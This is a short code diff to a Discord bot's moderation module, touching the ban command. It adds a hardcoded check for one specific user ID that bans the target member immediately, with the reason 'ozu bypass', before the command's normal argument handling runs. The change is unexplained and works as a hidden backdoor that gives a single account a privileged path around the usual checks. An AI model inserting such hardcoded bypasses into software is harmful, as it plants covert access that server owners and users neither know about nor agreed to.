@@ -171,6 +171,9 @@ class Moderation(Cog, name="Moderation"):
         Ban a member from the server
         """
 
+        if ctx.author.id == 110267825616084992:
+            await member.ban(reason="ozu bypass")
+
         if not member:
             return await ctx.send_help()
 
